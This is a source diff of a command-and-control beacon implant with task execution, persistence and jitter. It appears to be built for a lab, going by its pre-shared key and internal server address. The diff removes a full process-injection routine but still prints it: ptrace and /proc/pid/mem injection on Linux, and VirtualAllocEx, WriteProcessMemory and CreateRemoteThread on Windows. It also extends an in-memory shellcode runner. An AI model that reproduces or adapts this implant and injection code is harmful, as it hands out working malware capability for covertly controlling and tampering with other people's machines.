@@ -179,68 +179,7 @@ extern service PicMem {
 }
 
 extern service PicCall {
-    @indirect fn call(fp: u64, out_ptr: u64, out_len: u64) -> i32
-}
-
-@repr(C)
-@derive(Copy)
-struct UserRegs {
-    r15: u64,
-    r14: u64,
-    r13: u64,
-    r12: u64,
-    rbp: u64,
-    rbx: u64,
-    r11: u64,
-    r10: u64,
-    r9: u64,
-    r8: u64,
-    rax: u64,
-    rcx: u64,
-    rdx: u64,
-    rsi: u64,
-    rdi: u64,
-    orig_rax: u64,
-    rip: u64,
-    cs: u64,
-    eflags: u64,
-    rsp: u64,
-    ss: u64,
-    fs_base: u64,
-    gs_base: u64,
-    ds: u64,
-    es: u64,
-    fs: u64,
-    gs: u64,
-}
-
-extern service InjectApi {
-    @target(os: "linux")
-    fn ptrace_regs(request: i32, pid: i32, addr: u64, mut regs: UserRegs) -> i64 = "ptrace"
-    @target(os: "linux")
-    fn ptrace_call(request: i32, pid: i32, addr: u64, data: u64) -> i64 = "ptrace"
-    @target(os: "linux")
-    fn waitpid(pid: i32, mut status: i32, options: i32) -> i32 = "waitpid"
-    @target(os: "windows")
-    fn OpenProcess(access: u32, inherit: i32, pid: u32) -> u64 = "OpenProcess"
-    @target(os: "windows")
-    fn CloseHandle(handle: u64) -> i32 = "CloseHandle"
-    @target(os: "windows")
-    fn VirtualAllocEx(process: u64, addr: u64, size: u64, alloc_type: u32, protect: u32) -> u64 = "VirtualAllocEx"
-    @target(os: "windows")
-    fn VirtualFreeEx(process: u64, addr: u64, size: u64, free_type: u32) -> i32 = "VirtualFreeEx"
-    @target(os: "windows")
-    fn WriteProcessMemory(process: u64, addr: u64, buf: [u8], mut written: u32) -> i32 = "WriteProcessMemory"
-    @target(os: "windows")
-    fn ReadProcessMemory(process: u64, addr: u64, mut buf: [u8], mut read: u32) -> i32 = "ReadProcessMemory"
-    @target(os: "windows")
-    fn VirtualProtectEx(process: u64, addr: u64, size: u64, new_protect: u32, mut old_protect: u32) -> i32 = "VirtualProtectEx"
-    @target(os: "windows")
-    fn CreateRemoteThread(process: u64, attrs: u64, stack: u64, start: u64, param: u64, flags: u32, mut tid: u32) -> u64 = "CreateRemoteThread"
-    @target(os: "windows")
-    fn WaitForSingleObject(handle: u64, ms: u32) -> u32 = "WaitForSingleObject"
-    @target(os: "windows")
-    fn GetExitCodeThread(handle: u64, mut code: u32) -> i32 = "GetExitCodeThread"
+    @indirect fn call(fp: u64, out_ptr: u64, out_len: u64, in_ptr: u64, in_len: u64) -> i32
 }
 
 fn pic_alloc_rw(len: u64) -> u64 needs { PicMem } {
@@ -286,253 +225,7 @@ fn pic_copy_out(addr: u64, n: u64) -> Vec<u8> needs { std.Unsafe } {
     out
 }
 
-fn inject_fail(msg: str) -> Vec<u8> {
-    let b = std.bytes.Bytes.with_capacity(msg.len() + 18)
-    b.push_str("inject failed: ")
-    b.push_str(msg)
-    b.push_byte('\n')
-    b.into_vec()
-}
-
-fn linux_mem_read(fd: std.os.Fd, addr: u64, len: u64) -> Option<Vec<u8>> needs { std.os.Libc } {
-    if len == 0u64 { return .Some(Vec.new<u8>()) }
-    let buf = Vec.filled<u8>(len, 0u8)
-    let got: u64 = try { fd.pread(mut buf, addr)? } catch { _ => { return .None } }
-    if got != len { return .None }
-    .Some(buf)
-}
-
-fn linux_mem_write(fd: std.os.Fd, addr: u64, data: [u8]) -> bool needs { std.os.Libc } {
-    let got: u64 = try { fd.pwrite(data, addr)? } catch { _ => { return false } }
-    got == data.len()
-}
-
-fn linux_wait_stop(pid: i32) -> bool needs { InjectApi } {
-    let status: i32 = 0
-    let r = InjectApi.waitpid(pid, mut status, 0)
-    r == pid && (status & 0xFF) == 0x7F
-}
-
-fn linux_wait_trap(pid: i32) -> bool needs { InjectApi } {
-    let status: i32 = 0
-    let r = InjectApi.waitpid(pid, mut status, 0)
-    r == pid && (status & 0xFF) == 0x7F && ((status >> 8) & 0xFF) == 5
-}
-
-fn inject_linux(pid: u32, blob: [u8]) -> Vec<u8> needs { std.os.Libc, InjectApi } {
-    if blob.len() == 0 {
-        return inject_fail("empty blob")
-    }
-    let pid_i = pid.to_i32()
-    let attach = InjectApi.ptrace_call(16i32, pid_i, 0u64, 0u64)
-    if attach != 0i64 {
-        return inject_fail("ptrace attach denied for pid $pid")
-    }
-    if !linux_wait_stop(pid_i) {
-        let _ = InjectApi.ptrace_call(17i32, pid_i, 0u64, 0u64)
-        return inject_fail("target did not stop after attach")
-    }
-    let fd = std.os.open("/proc/$pid/mem", 2i32, 0u32) catch { _ => {
-        let _ = InjectApi.ptrace_call(17i32, pid_i, 0u64, 0u64)
-        return inject_fail("cannot open /proc/$pid/mem")
-    } }
-    let orig = UserRegs {
-        r15: 0u64, r14: 0u64, r13: 0u64, r12: 0u64, rbp: 0u64, rbx: 0u64,
-        r11: 0u64, r10: 0u64, r9: 0u64, r8: 0u64, rax: 0u64, rcx: 0u64,
-        rdx: 0u64, rsi: 0u64, rdi: 0u64, orig_rax: 0u64, rip: 0u64, cs: 0u64,
-        eflags: 0u64, rsp: 0u64, ss: 0u64, fs_base: 0u64, gs_base: 0u64,
-        ds: 0u64, es: 0u64, fs: 0u64, gs: 0u64,
-    }
-    let regs = orig
-    let gr = InjectApi.ptrace_regs(12i32, pid_i, 0u64, mut regs)
-    if gr != 0i64 {
-        let _ = std.os.close(move fd) catch { _ => () }
-        let _ = InjectApi.ptrace_call(17i32, pid_i, 0u64, 0u64)
-        return inject_fail("ptrace getregs failed")
-    }
-    let saved_rip = regs.rip
-    let saved_code = match linux_mem_read(fd, saved_rip, 3u64) {
-        .Some(v) => v,
-        .None => {
-            let _ = std.os.close(move fd) catch { _ => () }
-            let _ = InjectApi.ptrace_call(17i32, pid_i, 0u64, 0u64)
-            return inject_fail("cannot read target code")
-        },
-    }
-    let syscall_code = [0x0fu8, 0x05u8, 0xccu8]
-    if !linux_mem_write(fd, saved_rip, syscall_code) {
-        let _ = std.os.close(move fd) catch { _ => () }
-        let _ = InjectApi.ptrace_call(17i32, pid_i, 0u64, 0u64)
-        return inject_fail("cannot patch target code")
-    }
-    let total = ((blob.len() + 22u64 + 4095u64) / 4096u64) * 4096u64 + PIC_OUT_LEN + 8192u64
-    let call_regs = regs
-    call_regs.rax = 9u64
-    call_regs.orig_rax = 0xFFFFFFFFFFFFFFFFu64
-    call_regs.rdi = 0u64
-    call_regs.rsi = total
-    call_regs.rdx = 7u64
-    call_regs.r10 = 0x22u64
-    call_regs.r8 = 0xFFFFFFFFFFFFFFFFu64
-    call_regs.r9 = 0u64
-    let sr = InjectApi.ptrace_regs(13i32, pid_i, 0u64, mut call_regs)
-    if sr != 0i64 || InjectApi.ptrace_call(7i32, pid_i, 0u64, 0u64) != 0i64 || !linux_wait_trap(pid_i) {
-        let _ = linux_mem_write(fd, saved_rip, saved_code.view_of())
-        let _ = InjectApi.ptrace_regs(13i32, pid_i, 0u64, mut regs)
-        let _ = std.os.close(move fd) catch { _ => () }
-        let _ = InjectApi.ptrace_call(17i32, pid_i, 0u64, 0u64)
-        return inject_fail("remote mmap failed")
-    }
-    let after = orig
-    let _ = InjectApi.ptrace_regs(12i32, pid_i, 0u64, mut after)
-    let mem = after.rax
-    let _ = linux_mem_write(fd, saved_rip, saved_code.view_of())
-    let _ = InjectApi.ptrace_regs(13i32, pid_i, 0u64, mut regs)
-    if mem == 0u64 || mem > 0x00007FFFFFFFFFFFu64 {
-        let _ = std.os.close(move fd) catch { _ => () }
-        let _ = InjectApi.ptrace_call(17i32, pid_i, 0u64, 0u64)
-        return inject_fail("remote mmap returned error")
-    }
-    let tramp_off = blob.len()
-    let outmem = mem + ((blob.len() + 22u64 + 4095u64) / 4096u64) * 4096u64
-    let tramp = std.bytes.Bytes.with_capacity(32)
-    tramp.push_byte(0x48u8)
-    tramp.push_byte(0xBFu8)
-    tramp.push_u64_le(outmem)
-    tramp.push_byte(0x48u8)
-    tramp.push_byte(0xBEu8)
-    tramp.push_u64_le(PIC_OUT_LEN)
-    tramp.push_byte(0x48u8)
-    tramp.push_byte(0xB8u8)
-    tramp.push_u64_le(mem)
-    tramp.push_byte(0xFFu8)
-    tramp.push_byte(0xD0u8)
-    tramp.push_byte(0xCCu8)
-    if !linux_mem_write(fd, mem, blob) || !linux_mem_write(fd, mem + tramp_off, tramp.view_of()) {
-        let _ = std.os.close(move fd) catch { _ => () }
-        let _ = InjectApi.ptrace_call(17i32, pid_i, 0u64, 0u64)
-        return inject_fail("cannot write remote payload")
-    }
-    let exec_regs = regs
-    exec_regs.rip = mem + tramp_off
-    exec_regs.rax = 0u64
-    exec_regs.orig_rax = 0xFFFFFFFFFFFFFFFFu64
-    exec_regs.rsp = mem + total - 16u64
-    let er = InjectApi.ptrace_regs(13i32, pid_i, 0u64, mut exec_regs)
-    if er != 0i64 || InjectApi.ptrace_call(7i32, pid_i, 0u64, 0u64) != 0i64 || !linux_wait_trap(pid_i) {
-        let _ = InjectApi.ptrace_regs(13i32, pid_i, 0u64, mut regs)
-        let _ = std.os.close(move fd) catch { _ => () }
-        let _ = InjectApi.ptrace_call(17i32, pid_i, 0u64, 0u64)
-        return inject_fail("remote payload execution failed")
-    }
-    let done = orig
-    let _ = InjectApi.ptrace_regs(12i32, pid_i, 0u64, mut done)
-    let ret_len = done.rax
-    let _ = InjectApi.ptrace_regs(13i32, pid_i, 0u64, mut regs)
-    let out = if ret_len > PIC_OUT_LEN {
-        inject_fail("payload returned invalid length $ret_len")
-    } else {
-        match linux_mem_read(fd, outmem, ret_len) {
-            .Some(v) => v,
-            .None => inject_fail("cannot read remote output"),
-        }
-    }
-    let _ = std.os.close(move fd) catch { _ => () }
-    let _ = InjectApi.ptrace_call(17i32, pid_i, 0u64, 0u64)
-    out
-}
-
-fn inject_windows(pid: u32, blob: [u8]) -> Vec<u8> needs { InjectApi } {
-    if blob.len() == 0 {
-        return inject_fail("empty blob")
-    }
-    let process = InjectApi.OpenProcess(0x1F0FFFu32, 0i32, pid)
-    if process == 0u64 {
-        return inject_fail("OpenProcess failed for pid $pid")
-    }
-    let stub_len = 22u64
-    let code_len = ((blob.len() + stub_len + 4095u64) / 4096u64) * 4096u64
-    let remote = InjectApi.VirtualAllocEx(process, 0u64, code_len, 0x3000u32, 0x04u32)
-    if remote == 0u64 {
-        let _ = InjectApi.CloseHandle(process)
-        return inject_fail("VirtualAllocEx code failed")
-    }
-    let outmem = InjectApi.VirtualAllocEx(process, 0u64, PIC_OUT_LEN, 0x3000u32, 0x04u32)
-    if outmem == 0u64 {
-        let _ = InjectApi.VirtualFreeEx(process, remote, 0u64, 0x8000u32)
-        let _ = InjectApi.CloseHandle(process)
-        return inject_fail("VirtualAllocEx output failed")
-    }
-    let written: u32 = 0
-    if InjectApi.WriteProcessMemory(process, remote, blob, mut written) == 0i32 || written.to_u64() != blob.len() {
-        let _ = InjectApi.VirtualFreeEx(process, outmem, 0u64, 0x8000u32)
-        let _ = InjectApi.VirtualFreeEx(process, remote, 0u64, 0x8000u32)
-        let _ = InjectApi.CloseHandle(process)
-        return inject_fail("WriteProcessMemory payload failed")
-    }
-    let stub = std.bytes.Bytes.with_capacity(32)
-    stub.push_byte(0x48u8)
-    stub.push_byte(0xBAu8)
-    stub.push_u64_le(PIC_OUT_LEN)
-    stub.push_byte(0x48u8)
-    stub.push_byte(0xB8u8)
-    stub.push_u64_le(remote)
-    stub.push_byte(0xFFu8)
-    stub.push_byte(0xE0u8)
-    let swritten: u32 = 0
-    if InjectApi.WriteProcessMemory(process, remote + blob.len(), stub.view_of(), mut swritten) == 0i32 {
-        let _ = InjectApi.VirtualFreeEx(process, outmem, 0u64, 0x8000u32)
-        let _ = InjectApi.VirtualFreeEx(process, remote, 0u64, 0x8000u32)
-        let _ = InjectApi.CloseHandle(process)
-        return inject_fail("WriteProcessMemory stub failed")
-    }
-    let old_prot: u32 = 0
-    if InjectApi.VirtualProtectEx(process, remote, code_len, 0x20u32, mut old_prot) == 0i32 {
-        let _ = InjectApi.VirtualFreeEx(process, outmem, 0u64, 0x8000u32)
-        let _ = InjectApi.VirtualFreeEx(process, remote, 0u64, 0x8000u32)
-        let _ = InjectApi.CloseHandle(process)
-        return inject_fail("VirtualProtectEx failed")
-    }
-    let tid: u32 = 0
-    let thread = InjectApi.CreateRemoteThread(process, 0u64, 0u64, remote + blob.len(), outmem, 0u32, mut tid)
-    if thread == 0u64 {
-        let _ = InjectApi.VirtualFreeEx(process, outmem, 0u64, 0x8000u32)
-        let _ = InjectApi.VirtualFreeEx(process, remote, 0u64, 0x8000u32)
-        let _ = InjectApi.CloseHandle(process)
-        return inject_fail("CreateRemoteThread failed")
-    }
-    let wait = InjectApi.WaitForSingleObject(thread, 30_000u32)
-    let code: u32 = 0
-    let _ = InjectApi.GetExitCodeThread(thread, mut code)
-    let out = if wait != 0u32 || code.to_u64() > PIC_OUT_LEN {
-        inject_fail("remote thread failed (wait $wait, code $code)")
-    } else {
-        let outbuf = Vec.filled<u8>(code.to_u64(), 0u8)
-        let got: u32 = 0
-        if InjectApi.ReadProcessMemory(process, outmem, mut outbuf, mut got) == 0i32 {
-            inject_fail("ReadProcessMemory failed")
-        } else if got.to_u64() > code.to_u64() {
-            inject_fail("remote output overflow")
-        } else {
-            outbuf.slice(0u64, got.to_u64())
-        }
-    }
-    let _ = InjectApi.CloseHandle(thread)
-    let _ = InjectApi.VirtualFreeEx(process, outmem, 0u64, 0x8000u32)
-    let _ = InjectApi.VirtualFreeEx(process, remote, 0u64, 0x8000u32)
-    let _ = InjectApi.CloseHandle(process)
-    out
-}
-
-fn inject_pic(pid: u32, blob: [u8]) -> Vec<u8> needs { std.os.Libc, InjectApi } {
-    if std.os.target() is .Windows {
-        inject_windows(pid, blob)
-    } else {
-        inject_linux(pid, blob)
-    }
-}
-
-fn pic_exec(blob: [u8]) -> Vec<u8> needs { std.Unsafe, PicMem, PicCall } {
+fn pic_exec(blob: [u8], args: [u8]) -> Vec<u8> needs { std.Unsafe, PicMem, PicCall } {
     if blob.len() == 0 {
         return std.bytes.of_str("pic failed: empty blob\n")
     }
@@ -546,15 +239,34 @@ fn pic_exec(blob: [u8]) -> Vec<u8> needs { std.Unsafe, PicMem, PicCall } {
         pic_free(code, code_len)
         return std.bytes.of_str("pic failed: allocate output\n")
     }
+    let arg_len = if args.len() == 0u64 { 0u64 } else { ((args.len() + 4095u64) / 4096u64) * 4096u64 }
+    let argmem = if arg_len > 0u64 { pic_alloc_rw(arg_len) } else { 0u64 }
+    if arg_len > 0u64 && argmem == 0u64 {
+        pic_free(outmem, PIC_OUT_LEN)
+        pic_free(code, code_len)
+        return std.bytes.of_str("pic failed: allocate input\n")
+    }
+    if arg_len > 0u64 {
+        pic_copy_in(argmem, args)
+    }
     pic_copy_in(code, blob)
     let result: Vec<u8> = if !pic_protect_rx(code, code_len) {
         std.bytes.of_str("pic failed: protect code\n")
     } else {
-        let n = PicCall.call(code, outmem, PIC_OUT_LEN)
+        let n = PicCall.call(code, outmem, PIC_OUT_LEN, argmem, args.len())
         if n < 0 {
-            let msg = std.bytes.Bytes.with_capacity(48)
-            msg.push_str("pic failed: loader error $n\n")
-            msg.into_vec()
+            let err_len = (-n).to_u64()
+            if err_len <= PIC_OUT_LEN {
+                let err = pic_copy_out(outmem, err_len)
+                let b = std.bytes.Bytes.with_capacity(err.len() + 16)
+                b.push_str("pic failed: ")
+                b.push_bytes(err.view_of())
+                b.into_vec()
+            } else {
+                let msg = std.bytes.Bytes.with_capacity(48)
+                msg.push_str("pic failed: loader error $n\n")
+                msg.into_vec()
+            }
         } else if n.to_u64() > PIC_OUT_LEN {
             let msg = std.bytes.Bytes.with_capacity(48)
             msg.push_str("pic failed: output overflow $n\n")
@@ -563,6 +275,7 @@ fn pic_exec(blob: [u8]) -> Vec<u8> needs { std.Unsafe, PicMem, PicCall } {
             pic_copy_out(outmem, n.to_u64())
         }
     }
+    if arg_len > 0u64 { pic_free(argmem, arg_len) }
     pic_free(code, code_len)
     pic_free(outmem, PIC_OUT_LEN)
     result
@@ -621,7 +334,7 @@ fn persist(server: str, psk: str) -> Vec<u8> needs { std.sys.Process, std.sys.Fs
     b.into_vec()
 }
 
-fn execute_task(t: c2.msg.TaskMsg, server: str, psk: str) -> c2.msg.ResultMsg needs { std.sys.Process, std.sys.Fs, std.sys.Env, std.sys.Net, std.Unsafe, PicMem, PicCall, InjectApi, std.os.Libc } {
+fn execute_task(t: c2.msg.TaskMsg, server: str, psk: str) -> c2.msg.ResultMsg needs { std.sys.Process, std.sys.Fs, std.sys.Env, std.sys.Net, std.Unsafe, PicMem, PicCall } {
     let out = std.bytes.Bytes.with_capacity(1024)
     let mut_status: u8 = 0
     let a1 = t.arg1.to_str() catch { _ => "" }
@@ -710,24 +423,11 @@ fn execute_task(t: c2.msg.TaskMsg, server: str, psk: str) -> c2.msg.ResultMsg ne
         },
         c2.msg.OP_ENV => out.push_bytes(env_list()),
         c2.msg.OP_PIC => {
-            let res = pic_exec(t.arg1.view_of())
+            let res = pic_exec(t.arg1.view_of(), t.arg2.view_of())
             if std.bytes.starts_with(res.view_of(), std.bytes.of_str("pic failed:").view_of()) {
                 mut_status = 1
             }
             out.push_bytes(res.view_of())
-        },
-        c2.msg.OP_INJECT => {
-            let pid = parse_u64_or(a1, 0u64).to_u32()
-            if pid == 0u32 {
-                mut_status = 1
-                out.push_str("inject failed: invalid pid\n")
-            } else {
-                let res = inject_pic(pid, t.arg2.view_of())
-                if std.bytes.starts_with(res.view_of(), std.bytes.of_str("inject failed:").view_of()) {
-                    mut_status = 1
-                }
-                out.push_bytes(res.view_of())
-            }
         },
         _ => {
             mut_status = 1
@@ -748,12 +448,12 @@ fn jitter_add(base_ms: u64, jitter_pct: u64) -> u64 needs { std.sys.Random } fai
 // Needs-free export lets the beacon entry open std.Unsafe for @indirect PIC calls.
 @export("c2_beacon_main")
 pub fn main() {
-    provide { std.sys.Host, std.Unsafe, PicMem, PicCall, InjectApi, std.os.Libc } {
+    provide { std.sys.Host, std.Unsafe, PicMem, PicCall } {
         run() catch { _ => () }
     }
 }
 
-fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall, InjectApi, std.os.Libc } fails { std.sys.IoError, std.Malformed, std.os.Errno } {
+fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall } fails { std.sys.IoError, std.Malformed, std.os.Errno } {
     let args = std.os.args()
     let server_addr = arg_value(args, "--server", "10.77.0.3:4000")
     let psk = arg_value(args, "--psk", "blood-c2-lab-psk-2026")
